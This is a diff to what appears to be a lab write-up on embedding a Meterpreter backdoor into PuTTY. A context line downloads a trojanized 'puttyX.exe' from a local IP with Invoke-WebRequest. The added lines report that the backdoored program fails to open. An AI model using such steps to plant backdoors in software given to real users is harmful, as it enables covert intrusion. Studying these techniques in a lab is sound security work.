@@ -228,6 +228,17 @@ Invoke-WebRequest -Uri "http://10.0.17.47:8000/puttyX.exe" -OutFile "C:\Users\ch
 
 
 ### 6. Verify that a Meterpreter session is established
+
+** PROBLEM: ** 
+
+malware successfully embedded into putty. Putty is being uploaded to desktop and run from desktop but whenever I try to run the program it doesn't open.
+
+<img width="821" height="50" alt="image" src="https://github.com/user-attachments/assets/7a06a4c0-0567-42be-b41f-edb00dc3c323" />
+
+<img width="260" height="117" alt="image" src="https://github.com/user-attachments/assets/3930580e-79f0-472f-85d8-b7eb1d3bef87" />
+
+<img width="657" height="289" alt="image" src="https://github.com/user-attachments/assets/04fe9793-7539-432f-b48b-dc07a581814c" />
+
 ### 7. Verify that the original program still functions normally for the end user
 ### 8. Kill the session and restart the listener for subsequent tasks
 
